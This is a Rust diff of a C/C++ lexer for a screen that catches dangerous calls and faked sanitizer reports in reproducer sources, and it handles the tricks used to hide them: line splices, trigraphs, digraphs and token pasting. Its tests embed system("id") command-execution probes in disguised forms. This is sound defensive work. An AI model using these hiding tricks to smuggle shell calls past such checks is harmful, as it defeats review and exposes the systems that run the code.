+/// A token of a C or C++ source, outside comments and include arguments.
+/// A punctuator is spelled in its ordinary form (`%:` as `#`, `<%` as
+/// `{`), and a string holds the text of the adjacent literals it joins.
 #[derive(Debug, Clone, PartialEq, Eq)]
-enum Include {
-    Quoted(String),
-    Angled(String),
+struct Tok {
+    kind: Kind,
+    text: String,
+}
+
+impl Tok {
+    fn is(&self, punct: &str) -> bool {
+        self.kind == Kind::Punct && self.text == punct
+    }
+    fn ident(&self) -> Option<&str> {
+        (self.kind == Kind::Ident).then_some(self.text.as_str())
+    }
+    fn is_ident(&self, word: &str) -> bool {
+        self.kind == Kind::Ident && self.text == word
+    }
+}
+
+/// A directive other than an include, with the tokens of its line.
+#[derive(Debug, Clone, PartialEq, Eq)]
+struct Directive {
+    name: String,
+    toks: Vec<Tok>,
+}
+
+impl Directive {
+    /// Its tokens are code: a macro's definition, or a pragma (which can
+    /// make one function another). A condition, `#undef`, `#error` or
+    /// `#line` makes none.
+    fn makes_code(&self) -> bool {
+        matches!(self.name.as_str(), "define" | "pragma")
+    }
+}
+
+/// How an include names its file.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum Form {
+    Quoted,
+    Angled,
     /// A macro, or anything else that is not a file name as written.
-    Computed(String),
+    Computed,
+}
+
+/// An include directive (`#include`, `#include_next`, `#import`,
+/// `#embed`, `#__include_macros`) and the file it names.
+#[derive(Debug, Clone, PartialEq, Eq)]
+struct Include {
+    directive: String,
+    form: Form,
+    path: String,
 }
 
 impl Include {
-    fn path(&self) -> &str {
-        match self {
-            Include::Quoted(p) | Include::Angled(p) | Include::Computed(p) => p,
-        }
-    }
     fn written(&self) -> String {
-        match self {
-            Include::Quoted(p) => format!("\"{p}\""),
-            Include::Angled(p) => format!("<{p}>"),
-            Include::Computed(p) => p.clone(),
+        match self.form {
+            Form::Quoted => format!("#{} \"{}\"", self.directive, self.path),
+            Form::Angled => format!("#{} <{}>", self.directive, self.path),
+            Form::Computed => format!("#{} {}", self.directive, self.path),
         }
     }
+    /// What it names is compiled; `#embed` puts a file's bytes in an
+    /// initializer instead.
+    fn compiles(&self) -> bool {
+        self.directive != "embed"
+    }
+}
+
+/// The directives that name a file.
+const INCLUDES: &[&str] = &["include", "include_next", "import", "embed", "__include_macros"];
+
+/// The language mode a source is read in, as far as modes read a source
+/// differently: raw string literals (C++11 and GNU C) and digit
+/// separators (C++14 and C23).
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+struct Mode {
+    raw_strings: bool,
+    digit_separators: bool,
+}
+
+impl Mode {
+    const MODERN: Mode = Mode { raw_strings: true, digit_separators: true };
+    const EVERY: [Mode; 4] = [
+        Mode::MODERN,
+        Mode { raw_strings: true, digit_separators: false },
+        Mode { raw_strings: false, digit_separators: true },
+        Mode { raw_strings: false, digit_separators: false },
+    ];
 }
 
 /// What the screen reads of a C or C++ source.
 #[derive(Debug, Default)]
 struct Lexed {
-    idents: Vec<Ident>,
-    /// String literals, adjacent ones joined as the compiler joins them.
-    strings: Vec<String>,
+    code: Vec<Tok>,
+    directives: Vec<Directive>,
     includes: Vec<Include>,
+    /// A raw string literal was read as one: a mode without raw strings
+    /// reads its text as code.
+    raw_string: bool,
+    /// A digit separator was read as one: a mode without separators reads
+    /// a character literal from it.
+    separator: bool,
+    /// A trigraph sequence outside comments and literals. Within them, a
+    /// trigraph other than `??/` (a backslash, which joins lines and ends
+    /// no literal) changes a character of the comment or the literal and
+    /// nothing of what the code is.
+    trigraph: bool,
 }
 
-/// The token before the one being read, as far as the screen needs it.
-#[derive(Debug, Clone, Copy, PartialEq, Eq)]
-enum Last {
-    Other,
-    /// `.` or `->`: an identifier after it is a member.
-    Member,
-    /// A string literal: one right after it is joined to it.
-    Str,
+impl Lexed {
+    /// The code, then each directive's line.
+    fn streams(&self) -> impl Iterator<Item = (Option<&Directive>, &[Tok])> {
+        std::iter::once((None, self.code.as_slice())).chain(self.directives.iter().map(|d| (Some(d), d.toks.as_slice())))
+    }
+    /// String literals, adjacent ones joined as the compiler joins them.
+    fn strings(&self) -> impl Iterator<Item = &str> {
+        self.streams().flat_map(|(_, toks)| toks.iter()).filter(|t| t.kind == Kind::Str).map(|t| t.text.as_str())
+    }
 }
 
 fn ident_byte(c: u8) -> bool {
     c.is_ascii_alphanumeric() || c == b'_' || c == b'$' || c >= 0x80
 }
 
-/// Where a comment that starts at `i` ends, if one does.
+fn blank(c: u8) -> bool {
+    matches!(c, b' ' | b'\t' | 0x0b | 0x0c)
+}
+
+/// The first trigraph sequence (`??/`, `??=`, …), which compilers in a
+/// strict ISO mode read as another character and others as written.
+fn trigraph(src: &str) -> Option<String> {
+    src.as_bytes().windows(3).find(|w| w[0] == b'?' && w[1] == b'?' && b"=/'()!<>-".contains(&w[2])).map(|w| String::from_utf8_lossy(w).into_owned())
+}
+
+/// The source with its trigraphs read, as a strict ISO mode reads them.
+fn with_trigraphs(src: &str) -> String {
+    let b = src.as_bytes();
+    let mut out = Vec::with_capacity(b.len());
+    let mut i = 0;
+    while i < b.len() {
+        let read = (i + 2 < b.len() && b[i] == b'?' && b[i + 1] == b'?')
+            .then(|| match b[i + 2] {
+                b'=' => Some(b'#'),
+                b'/' => Some(b'\\'),
+                b'\'' => Some(b'^'),
+                b'(' => Some(b'['),
+                b')' => Some(b']'),
+                b'!' => Some(b'|'),
+                b'<' => Some(b'{'),
+                b'>' => Some(b'}'),
+                b'-' => Some(b'~'),
+                _ => None,
+            })
+            .flatten();
+        match read {
+            Some(c) => {
+                out.push(c);
+                i += 3;
+            }
+            None => {
+                out.push(b[i]);
+                i += 1;
+            }
+        }
+    }
+    String::from_utf8_lossy(&out).into_owned()
+}
+
+/// The source as the compilers' first phases leave it: a line ends at
+/// `\r\n`, `\n` or a lone `\r`, and a backslash at the end of a line,
+/// blanks after it or not, joins it to the next (gcc and clang warn about
+/// the blanks, and join).
+fn spliced(src: &str) -> String {
+    let t = src.replace("\r\n", "\n").replace('\r', "\n");
+    let b = t.as_bytes();
+    let mut out = Vec::with_capacity(b.len());
+    let mut i = 0;
+    while i < b.len() {
+        if b[i] == b'\\' {
+            let mut j = i + 1;
+            while j < b.len() && blank(b[j]) {
+                j += 1;
+            }
+            if b.get(j) == Some(&b'\n') {
+                i = j + 1;
+                continue;
+            }
+        }
+        out.push(b[i]);
+        i += 1;
+    }
+    // Only ASCII bytes were taken out, so what is left is UTF-8 still.
+    String::from_utf8_lossy(&out).into_owned()
+}
+
+/// Where a comment that starts at `i` ends, if one does: past `*/`, or at
+/// the newline that ends a `//` comment.
 fn comment_end(t: &str, i: usize) -> Option<usize> {
     let rest = &t[i..];
     if rest.starts_with("//") {
@@ -423,19 +799,36 @@ fn comment_end(t: &str, i: usize) -> Option<usize> {
     rest.strip_prefix("/*").map(|body| body.find("*/").map(|e| i + 2 + e + 2).unwrap_or(t.len()))
 }
 
-/// The next byte after `i` that is neither blank nor in a comment.
-fn next_significant(t: &str, mut i: usize) -> Option<u8> {
+/// Past blanks and comments from `i`, on one logical line (a comment that
+/// spans lines keeps it one).
+fn skip_blanks(t: &str, mut i: usize) -> usize {
     let b = t.as_bytes();
     while i < b.len() {
-        if b[i].is_ascii_whitespace() {
+        if blank(b[i]) {
             i += 1;
         } else if let Some(e) = comment_end(t, i) {
             i = e;
         } else {
-            return Some(b[i]);
+            break;
         }
     }
-    None
+    i
+}
+
+/// The end of the logical line from `i`: its newline, outside comments
+/// and literals.
+fn line_end(t: &str, mut i: usize) -> usize {
+    let b = t.as_bytes();
+    while i < b.len() && b[i] != b'\n' {
+        if let Some(e) = comment_end(t, i) {
+            i = e;
+        } else if b[i] == b'"' || b[i] == b'\'' {
+            i = quoted(t, i, b[i]).1;
+        } else {
+            i += 1;
+        }
+    }
+    i
 }
 
 /// A literal quoted by `q` that starts at `i`: its text and where it
@@ -448,7 +841,7 @@ fn quoted(t: &str, i: usize, q: u8) -> (String, usize) {
         j += if b[j] == b'\\' { 2 } else { 1 };
     }
     let end = j.min(b.len());
-    let text = t[(i + 1).min(end)..end].to_string();
+    let text = t.get((i + 1).min(end)..end).unwrap_or("").to_string();
     // The closing quote is consumed; the end of an unterminated line is not.
     (text, if b.get(end) == Some(&q) { end + 1 } else { end })
 }
@@ -466,48 +859,128 @@ fn raw_string(t: &str, i: usize) -> (String, usize) {
     }
 }
 
-/// The argument of an include directive, from the end of its name to the
-/// end of its line.
-fn include_argument(arg: &str) -> Include {
-    let mut a = arg.trim();
-    while let Some(rest) = a.strip_prefix("/*") {
-        a = rest.find("*/").map(|e| rest[e + 2..].trim_start()).unwrap_or("");
-    }
-    let close = |open: char, close: char| a.strip_prefix(open).and_then(|r| r.find(close).map(|e| r[..e].to_string()));
-    if let Some(p) = close('"', '"') {
-        Include::Quoted(p)
-    } else if let Some(p) = close('<', '>') {
-        Include::Angled(p)
-    } else {
-        Include::Computed(a.split("//").next().unwrap_or("").trim().to_string())
-    }
+/// The file an include names, its argument starting at `i`, and the end
+/// of its line: what follows the file's name on the line is no code.
+fn include_argument(t: &str, i: usize, directive: &str) -> (Include, usize) {
+    let b = t.as_bytes();
+    let s = skip_blanks(t, i);
+    let end = line_end(t, s);
+    let named = match b.get(s) {
+        Some(b'"') => t[s + 1..end].find('"').map(|e| (Form::Quoted, t[s + 1..s + 1 + e].to_string())),
+        Some(b'<') => t[s + 1..end].find('>').map(|e| (Form::Angled, t[s + 1..s + 1 + e].to_string())),
+        _ => None,
+    };
+    let (form, path) = named.unwrap_or_else(|| (Form::Computed, t[s..end].split("//").next().unwrap_or("").split("/*").next().unwrap_or("").trim().to_string()));
+    (Include { directive: directive.to_string(), form, path }, end)
 }
 
-/// A string literal read: joined to the one before it when nothing but
-/// blanks and comments stand between them.
-fn push_string(out: &mut Lexed, s: String, last: &mut Last) {
-    match (out.strings.last_mut(), *last) {
-        (Some(prev), Last::Str) => prev.push_str(&s),
-        _ => out.strings.push(s),
+/// The punctuators the screen tells apart, longest first, each with the
+/// spelling it stands for.
+const PUNCTUATORS: &[(&str, &str)] = &[
+    ("%:%:", "##"),
+    ("...", "..."),
+    ("<<=", "<<="),
+    (">>=", ">>="),
+    ("->", "->"),
+    ("++", "++"),
+    ("--", "--"),
+    ("<<", "<<"),
+    (">>", ">>"),
+    ("<=", "<="),
+    (">=", ">="),
+    ("==", "=="),
+    ("!=", "!="),
+    ("&&", "&&"),
+    ("||", "||"),
+    ("*=", "*="),
+    ("/=", "/="),
+    ("%=", "%="),
+    ("+=", "+="),
+    ("-=", "-="),
+    ("&=", "&="),
+    ("^=", "^="),
+    ("|=", "|="),
+    ("##", "##"),
+    ("::", "::"),
+    ("<:", "["),
+    (":>", "]"),
+    ("<%", "{"),
+    ("%>", "}"),
+    ("%:", "#"),
+];
+
+/// The token that starts at `i`, and where it ends.
+fn token(t: &str, i: usize, mode: Mode, out: &mut Lexed) -> (Tok, usize) {
+    let b = t.as_bytes();
+    let n = b.len();
+    let c = b[i];
+    let literal = |kind: Kind, (text, end): (String, usize)| (Tok { kind, text }, end);
+    if c == b'"' {
+        return literal(Kind::Str, quoted(t, i, b'"'));
     }
-    *last = Last::Str;
+    if c == b'\'' {
+        return literal(Kind::Char, quoted(t, i, b'\''));
+    }
+    if c.is_ascii_digit() || (c == b'.' && b.get(i + 1).is_some_and(u8::is_ascii_digit)) {
+        // A number, as the preprocessor reads one.
+        let mut j = i + 1;
+        while j < n {
+            let d = b[j];
+            if ident_byte(d) || d == b'.' || ((d == b'+' || d == b'-') && matches!(b[j - 1], b'e' | b'E' | b'p' | b'P')) {
+                j += 1;
+            } else if d == b'\'' && mode.digit_separators && b.get(j + 1).is_some_and(|x| ident_byte(*x)) {
+                out.separator = true;
+                j += 1;
+            } else {
+                break;
+            }
+        }
+        return (Tok { kind: Kind::Number, text: t[i..j].to_string() }, j);
+    }
+    if ident_byte(c) {
+        let mut j = i + 1;
+        while j < n && ident_byte(b[j]) {
+            j += 1;
+        }
+        let name = &t[i..j];
+        // A literal's encoding prefix (`L"…"`, `u8'…'`, `R"(…)"`).
+        match (name, b.get(j)) {
+            ("L" | "u" | "U" | "u8", Some(b'"')) => return literal(Kind::Str, quoted(t, j, b'"')),
+            ("L" | "u" | "U" | "u8", Some(b'\'')) => return literal(Kind::Char, quoted(t, j, b'\'')),
+            ("R" | "LR" | "uR" | "UR" | "u8R", Some(b'"')) if mode.raw_strings => {
+                out.raw_string = true;
+                return literal(Kind::Str, raw_string(t, j));
+            }
+            _ => {}
+        }
+        return (Tok { kind: Kind::Ident, text: name.to_string() }, j);
+    }
+    if t[i..].starts_with("??") && b.get(i + 2).is_some_and(|x| b"=/'()!<>-".contains(x)) {
+        out.trigraph = true;
+    }
+    if let Some((p, spelled)) = PUNCTUATORS.iter().find(|(p, _)| t[i..].starts_with(p)) {
+        return (Tok { kind: Kind::Punct, text: spelled.to_string() }, i + p.len());
+    }
+    (Tok { kind: Kind::Punct, text: (c as char).to_string() }, i + 1)
 }
 
-/// Read a C or C++ source the way the compiler does, as far as the screen
-/// needs: lines are spliced at a backslash-newline first, then comments,
-/// string and character literals (with their prefixes, raw strings
-/// included), numbers (digit separators included), identifiers and the
-/// file names of include directives are told apart.
-fn lex(src: &str) -> Lexed {
-    let t = src.replace("\\\r\n", "").replace("\\\n", "");
+/// Read a C or C++ source the way the compilers do, as far as the screen
+/// needs, in one language mode: line ends and splices first, then
+/// comments, literals (with their prefixes), numbers, identifiers,
+/// punctuators (digraphs spelled as what they stand for), directives (a
+/// `#` or `%:` first on a line, blanks and comments after it or not) and
+/// the files include directives name.
+fn lex(src: &str, mode: Mode) -> Lexed {
+    let t = spliced(src);
     let b = t.as_bytes();
     let n = b.len();
     let mut out = Lexed::default();
-    let (mut i, mut line_start, mut last) = (0usize, true, Last::Other);
+    let (mut i, mut line_start, mut in_directive) = (0usize, true, false);
     while i < n {
         let c = b[i];
         if c == b'\n' {
             line_start = true;
+            in_directive = false;
             i += 1;
             continue;
         }
@@ -519,93 +992,346 @@ fn lex(src: &str) -> Lexed {
             i = e;
             continue;
         }
-        let at_line_start = std::mem::replace(&mut line_start, false);
-        if c == b'#' && at_line_start {
-            // A directive. An include's argument is a file name, not code;
-            // any other directive's text is read as code.
-            let mut j = i + 1;
-            while j < n && (b[j] == b' ' || b[j] == b'\t') {
-                j += 1;
-            }
-            let start = j;
+        let first = std::mem::replace(&mut line_start, false);
+        let rest = &t[i..];
+        let hash = if rest.starts_with("##") || rest.starts_with("%:%:") {
+            0
+        } else if c == b'#' {
+            1
+        } else if rest.starts_with("%:") {
+            2
+        } else {
+            0
+        };
+        if first && !in_directive && hash > 0 {
+            let s = skip_blanks(&t, i + hash);
+            let mut j = s;
             while j < n && ident_byte(b[j]) {
                 j += 1;
             }
-            last = Last::Other;
-            if matches!(&t[start..j], "include" | "include_next" | "import") {
-                let eol = t[j..].find('\n').map(|e| j + e).unwrap_or(n);
-                out.includes.push(include_argument(&t[j..eol]));
-                i = eol;
+            let name = t[s..j].to_string();
+            if INCLUDES.contains(&name.as_str()) {
+                let (inc, end) = include_argument(&t, j, &name);
+                out.includes.push(inc);
+                i = end;
             } else {
+                out.directives.push(Directive { name, toks: Vec::new() });
+                in_directive = true;
                 i = j;
             }
             continue;
         }
-        if c == b'"' || c == b'\'' {
-            let (s, e) = quoted(&t, i, c);
-            if c == b'"' {
-                push_string(&mut out, s, &mut last);
-            } else {
-                last = Last::Other;
-            }
-            i = e;
-            continue;
-        }
-        if c.is_ascii_digit() || (c == b'.' && b.get(i + 1).is_some_and(u8::is_ascii_digit)) {
-            // A number, as the preprocessor reads one.
-            let mut j = i + 1;
-            while j < n {
-                let d = b[j];
-                if ident_byte(d) || d == b'.' || ((d == b'+' || d == b'-') && matches!(b[j - 1], b'e' | b'E' | b'p' | b'P')) || (d == b'\'' && b.get(j + 1).is_some_and(|x| ident_byte(*x))) {
-                    j += 1;
-                } else {
-                    break;
-                }
-            }
-            last = Last::Other;
-            i = j;
-            continue;
-        }
-        if ident_byte(c) {
-            let mut j = i + 1;
-            while j < n && ident_byte(b[j]) {
-                j += 1;
-            }
-            let name = &t[i..j];
-            // A literal's encoding prefix (`L"…"`, `u8'…'`, `R"(…)"`).
-            if j < n && (b[j] == b'"' || b[j] == b'\'') && matches!(name, "L" | "u" | "U" | "u8" | "R" | "LR" | "uR" | "UR" | "u8R") {
-                if b[j] == b'"' {
-                    let (s, e) = if name.ends_with('R') { raw_string(&t, j) } else { quoted(&t, j, b'"') };
-                    push_string(&mut out, s, &mut last);
-                    i = e;
-                } else {
-                    let (_, e) = quoted(&t, j, b'\'');
-                    last = Last::Other;
-                    i = e;
-                }
-                continue;
-            }
-            out.idents.push(Ident { name: name.to_string(), member: last == Last::Member, called: next_significant(&t, j) == Some(b'(') });
-            last = Last::Other;
-            i = j;
-            continue;
-        }
-        if t[i..].starts_with("...") {
-            last = Last::Other;
-            i += 3;
-            continue;
-        }
-        last = match c {
-            b'.' => Last::Member,
-            b'-' if b.get(i + 1) == Some(&b'>') => {
-                i += 1;
-                Last::Member
-            }
-            _ => Last::Other,
+        let (tok, end) = token(&t, i, mode, &mut out);
+        let stream = match (in_directive, out.directives.last_mut()) {
+            (true, Some(d)) => &mut d.toks,
+            _ => &mut out.code,
         };
-        i += 1;
+        match stream.last_mut() {
+            Some(prev) if prev.kind == Kind::Str && tok.kind == Kind::Str => prev.text.push_str(&tok.text),
+            _ => stream.push(tok),
+        }
+        i = end;
     }
     out
+}
+
+/// A source in every reading compilers give it: with and without its
+/// trigraphs read, and, where it holds a raw string or a digit separator,
+/// in each mode that reads those differently.
+fn readings(src: &str) -> Vec<Lexed> {
+    let mut texts = vec![src.to_string()];
+    if trigraph(src).is_some() {
+        texts.push(with_trigraphs(src));
+    }
+    let mut out = Vec::new();
+    for t in &texts {
+        let modern = lex(t, Mode::MODERN);
+        let differs = modern.raw_string || modern.separator;
+        out.push(modern);
+        if differs {
+            out.extend(Mode::EVERY[1..].iter().map(|m| lex(t, *m)));
+        }
+    }
+    out
+}
+
+/// The identifier at `k` is a member: it follows `.` or `->`.
+fn member(toks: &[Tok], k: usize) -> bool {
+    k > 0 && (toks[k - 1].is(".") || toks[k - 1].is("->"))
+}
+
+/// The identifiers of a stream that are no member.
+fn names(toks: &[Tok]) -> impl Iterator<Item = &Tok> {
+    toks.iter().enumerate().filter(|(k, t)| t.kind == Kind::Ident && !member(toks, *k)).map(|(_, t)| t)
+}
+
+/// The identifier at `k` is called (or declared, or defined, as a
+/// function): `name(`, or in parentheses, `(name)(`, `(*name)(`.
+fn called(toks: &[Tok], k: usize) -> bool {
+    if toks.get(k + 1).is_some_and(|t| t.is("(")) {
+        return true;
+    }
+    let (mut j, mut opened) = (k, 0);
+    while j > 0 && (toks[j - 1].is("(") || toks[j - 1].is("*") || toks[j - 1].is("&")) {
+        opened += usize::from(toks[j - 1].is("("));
+        j -= 1;
+    }
+    let (mut e, mut closed) = (k + 1, 0);
+    while closed < opened && toks.get(e).is_some_and(|t| t.is(")")) {
+        closed += 1;
+        e += 1;
+    }
+    closed > 0 && toks.get(e).is_some_and(|t| t.is("("))
+}
+
+/// What may follow an object: no function is assigned, indexed,
+/// incremented or reached through.
+const OBJECT_NEXT: &[&str] = &["->", ".", "[", "++", "--", "=", "+=", "-=", "*=", "/=", "%=", "&=", "|=", "^=", "<<=", ">>="];
+
+/// The identifier at `k` cannot be a function there: a member, a label or
+/// a jump to one, or an object.
+fn not_a_function(toks: &[Tok], k: usize) -> bool {
+    let prev = k.checked_sub(1).map(|p| &toks[p]);
+    let next = toks.get(k + 1);
+    if member(toks, k) || prev.is_some_and(|p| p.is_ident("goto")) {
+        return true;
+    }
+    let label = next.is_some_and(|n| n.is(":")) && prev.is_none_or(|p| p.is(";") || p.is("{") || p.is("}") || p.is(":"));
+    label || next.is_some_and(|n| n.kind == Kind::Punct && OBJECT_NEXT.contains(&n.text.as_str())) || prev.is_some_and(|p| p.is("++") || p.is("--"))
+}
+
+/// Qualifiers a declarator may carry before its name.
+const QUALIFIERS: &[&str] = &["const", "volatile", "restrict", "__restrict", "__restrict__", "_Atomic", "_Nonnull", "_Nullable", "__unaligned"];
+
+/// The types the language names, after which `(` opens a declarator
+/// (`int (*name)(void)`).
+const BUILTIN_TYPES: &[&str] = &["void", "char", "short", "int", "long", "float", "double", "signed", "unsigned", "_Bool", "bool", "wchar_t", "char8_t", "char16_t", "char32_t", "auto", "__int128", "_Complex"];
+
+/// Words before a name that make it no declarator.
+const NOT_TYPES: &[&str] = &[
+    "return", "goto", "case", "default", "sizeof", "_Alignof", "alignof", "__alignof__", "if", "else", "while", "for", "do", "switch", "break", "continue", "throw", "new", "delete", "typeof", "__typeof__",
+    "typeof_unqual", "decltype", "co_return", "co_yield", "co_await", "operator", "and", "or", "not", "xor", "bitand", "bitor", "compl", "not_eq", "and_eq", "or_eq", "xor_eq",
+];
+
+/// Whether the identifier at `k` is the name a declaration declares (a
+/// variable, a parameter, a member, a typedef), and if so how many
+/// parentheses of its own it sits in (`int (*name)(void)`): a type before
+/// it, back to where a declaration starts, and after it what may follow
+/// a declarator. `continuing`: the statement is a declaration at this
+/// depth already, so a name after its `,` is one of its declarators.
+fn declarator(toks: &[Tok], k: usize, continuing: bool) -> Option<usize> {
+    let next = toks.get(k + 1)?;
+    if !(next.kind == Kind::Punct && matches!(next.text.as_str(), ";" | "," | "=" | "[" | ")" | ":" | "{")) {
+        return None;
+    }
+    let mut j = k;
+    let prefix = |t: &Tok| t.is("*") || t.is("&") || t.is("&&") || t.ident().is_some_and(|w| QUALIFIERS.contains(&w));
+    while j > 0 && prefix(&toks[j - 1]) {
+        j -= 1;
+    }
+    let mut parens = 0;
+    if j > 1 && toks[j - 1].is("(") && toks[j - 2].ident().is_some_and(|w| BUILTIN_TYPES.contains(&w)) {
+        parens = 1;
+        j -= 1;
+    }
+    let mut types = 0;
+    while j > 0 {
+        let p = &toks[j - 1];
+        match p.kind {
+            Kind::Ident if NOT_TYPES.contains(&p.text.as_str()) => return None,
+            Kind::Ident => {
+                types += 1;
+                j -= 1;
+            }
+            Kind::Punct if p.is("::") => j -= 1,
+            Kind::Punct if p.is(">") || p.is(">>") => {
+                // A template's arguments.
+                let mut depth = 0i32;
+                while j > 0 {
+                    let q = &toks[j - 1];
+                    if q.is(">") {
+                        depth += 1;
+                    } else if q.is(">>") {
+                        depth += 2;
+                    } else if q.is("<") {
+                        depth -= 1;
+                    } else if q.is(";") || q.is("{") || q.is("}") {
+                        return None;
+                    }
+                    j -= 1;
+                    if depth <= 0 {
+                        break;
+                    }
+                }
+                types += 1;
+            }
+            Kind::Punct if matches!(p.text.as_str(), ";" | "{" | "}" | "(" | "," | ":") => break,
+            _ => return None,
+        }
+    }
+    (types > 0 || (continuing && j > 0 && toks[j - 1].is(","))).then_some(parens)
+}
+
+/// The `{` at `k` opens an enumeration's list (`enum {`, `enum tag {`,
+/// `enum class tag : int {`).
+fn opens_enum(toks: &[Tok], k: usize) -> bool {
+    (1..=5).any(|back| k >= back && toks[k - back].is_ident("enum") && toks[k - back + 1..k].iter().all(|t| t.kind == Kind::Ident || t.is(":") || t.is("::")))
+}
+
+/// A scope of names the code declares.
+struct Scope {
+    paren: bool,
+    enumerators: bool,
+    names: HashSet<String>,
+}
+
+/// The first name of `listed` the code uses where it could be the
+/// function of that name: no member, label or object, and no name the
+/// code declares in a scope that encloses the use (a block, the
+/// parameters of the function whose body it is, an enumeration's
+/// constants). A macro's definition and a pragma are read whole: a
+/// listed name in one is used wherever the macro is.
+fn designator(l: &Lexed, listed: &dyn Fn(&str) -> bool) -> Option<String> {
+    if let Some(name) = designator_in_code(&l.code, listed) {
+        return Some(name);
+    }
+    l.directives.iter().filter(|d| d.makes_code()).find_map(|d| (0..d.toks.len()).find(|k| d.toks[*k].ident().is_some_and(listed) && !not_a_function(&d.toks, *k)).map(|k| d.toks[k].text.clone()))
+}
+
+fn designator_in_code(toks: &[Tok], listed: &dyn Fn(&str) -> bool) -> Option<String> {
+    let mut scopes = vec![Scope { paren: false, enumerators: false, names: HashSet::new() }];
+    // The names of the parentheses just closed, for the block they open
+    // (a function's parameters, a `for`'s declarations).
+    let mut carried: Option<HashSet<String>> = None;
+    // The depth at which the current statement is a declaration.
+    let mut declaring: Option<usize> = None;
+    for (k, t) in toks.iter().enumerate() {
+        let next = toks.get(k + 1);
+        match t.kind {
+            Kind::Punct => match t.text.as_str() {
+                "{" => {
+                    let names = carried.take().unwrap_or_default();
+                    scopes.push(Scope { paren: false, enumerators: opens_enum(toks, k), names });
+                    declaring = None;
+                }
+                "}" => {
+                    while scopes.len() > 1 {
+                        if !scopes.pop().is_some_and(|s| s.paren) {
+                            break;
+                        }
+                    }
+                    declaring = None;
+                    carried = None;
+                }
+                "(" => {
+                    scopes.push(Scope { paren: true, enumerators: false, names: HashSet::new() });
+                    carried = None;
+                }
+                ")" => {
+                    if scopes.len() > 1 && scopes.last().is_some_and(|s| s.paren) {
+                        let closed = scopes.pop().map(|s| s.names).unwrap_or_default();
+                        carried = next.is_some_and(|n| n.is("{")).then_some(closed);
+                    }
+                    if declaring.is_some_and(|d| d > scopes.len()) {
+                        declaring = None;
+                    }
+                }
+                ";" => {
+                    if declaring.is_some_and(|d| d >= scopes.len()) {
+                        declaring = None;
+                    }
+                    carried = None;
+                }
+                _ => {}
+            },
+            Kind::Ident => {
+                let name = t.text.as_str();
+                let depth = scopes.len();
+                let prev = k.checked_sub(1).map(|p| &toks[p]);
+                if scopes[depth - 1].enumerators && prev.is_some_and(|p| p.is("{") || p.is(",")) && next.is_some_and(|n| n.is(",") || n.is("}") || n.is("=")) {
+                    // An enumeration's constant belongs to the scope around it.
+                    scopes[depth.saturating_sub(2)].names.insert(name.to_string());
+                    continue;
+                }
+                if !member(toks, k) {
+                    if let Some(parens) = declarator(toks, k, declaring == Some(depth)) {
+                        let at = depth.saturating_sub(1 + parens);
+                        scopes[at].names.insert(name.to_string());
+                        declaring = Some(at + 1);
+                        continue;
+                    }
+                }
+                if listed(name) && !not_a_function(toks, k) && !scopes.iter().any(|s| s.names.contains(name)) {
+                    return Some(name.to_string());
+                }
+            }
+            _ => {}
+        }
+    }
+    None
+}
+
+/// The names inside attribute lists (`__attribute__((…))`, `[[…]]`,
+/// `__declspec(…)`), without the underscores that may surround them.
+fn attribute_names(toks: &[Tok]) -> Vec<&str> {
+    let mut out = Vec::new();
+    let mut k = 0;
+    while k < toks.len() {
+        let t = &toks[k];
+        let open = if t.ident().is_some_and(|w| matches!(w, "__attribute__" | "__attribute" | "__declspec")) && toks.get(k + 1).is_some_and(|n| n.is("(")) {
+            Some((k + 1, "(", ")"))
+        } else if t.is("[") && toks.get(k + 1).is_some_and(|n| n.is("[")) {
+            Some((k, "[", "]"))
+        } else {
+            None
+        };
+        let Some((start, open, close)) = open else {
+            k += 1;
+            continue;
+        };
+        let (mut depth, mut j) = (0i32, start);
+        while j < toks.len() {
+            let u = &toks[j];
+            if u.is(open) {
+                depth += 1;
+            } else if u.is(close) {
+                depth -= 1;
+                if depth == 0 {
+                    break;
+                }
+            } else if let Some(w) = u.ident() {
+                out.push(w.trim_start_matches("__").trim_end_matches("__"));
+            }
+            j += 1;
+        }
+        k = j + 1;
+    }
+    out
+}
+
+/// A report's first words a stream spells as code, which `#` makes a
+/// string of (`#define S(x) #x`, `S(ERROR: AddressSanitizer: …)`).
+fn headline_tokens(toks: &[Tok]) -> Option<&'static str> {
+    for (k, t) in toks.iter().enumerate() {
+        let Some(w) = t.ident() else { continue };
+        if let Some(name) = REPORT_NAMES.iter().find(|n| w.contains(**n)) {
+            return Some(name);
+        }
+        let then = |d: usize, f: &dyn Fn(&Tok) -> bool| toks.get(k + d).is_some_and(f);
+        if w == "runtime" && then(1, &|n| n.is_ident("error")) && then(2, &|n| n.is(":")) {
+            return Some("runtime error:");
+        }
+        if w == "Assertion" || (w.eq_ignore_ascii_case("assertion") && then(1, &|n| n.is_ident("failed"))) {
+            return Some("Assertion … failed");
+        }
+    }
+    None
+}
+
+/// Token pasting (`##`, `%:%:`), but for the comma a variadic macro
+/// drops (`, ##__VA_ARGS__`).
+fn pasting(toks: &[Tok]) -> bool {
+    toks.iter().enumerate().any(|(k, t)| t.is("##") && !(k > 0 && toks[k - 1].is(",") && toks.get(k + 1).is_some_and(|n| n.is_ident("__VA_ARGS__"))))
 }
 
 /// An allocator the reproducer defines and hands to the target: a
@@ -683,41 +1409,142 @@ pub fn allocation_failure_injection<'a>(sources: impl IntoIterator<Item = &'a st
 mod tests {
     use super::*;
 
-    fn called(src: &str, name: &str) -> bool {
-        lex(src).idents.iter().any(|i| i.name == name && i.called)
+    fn called_in(src: &str, name: &str) -> bool {
+        let l = lex(src, Mode::MODERN);
+        let found = l.streams().any(|(_, toks)| (0..toks.len()).any(|k| toks[k].is_ident(name) && called(toks, k)));
+        found
+    }
+
+    fn include(directive: &str, form: Form, path: &str) -> Include {
+        Include { directive: directive.into(), form, path: path.into() }
     }
 
     /// The screen reads a source as the compiler does: a spliced line is
     /// one line, comments and literals hold no code, adjacent literals
-    /// are one, and an include's argument is a file name.
+    /// are one, a directive's line is its own, and an include's argument
+    /// is a file name.
     #[test]
     fn a_source_is_read_the_way_the_compiler_reads_it() {
-        assert!(called("int main(void){ sys\\\ntem(\"id\"); }", "system"), "a backslash-newline splices the name");
-        assert!(!called("/* system(\"id\") */ int x;\n// system(\"id\")\nint y;", "system"));
-        assert!(called("const char *u = \"http://x\"; system(\"id\");", "system"), "a `//` inside a string opens no comment");
-        assert!(called("char q = '\"'; system(\"id\");", "system"), "a quote in a character literal opens no string");
-        assert!(called("int n = 1'000'000; system(\"id\");", "system"), "digit separators");
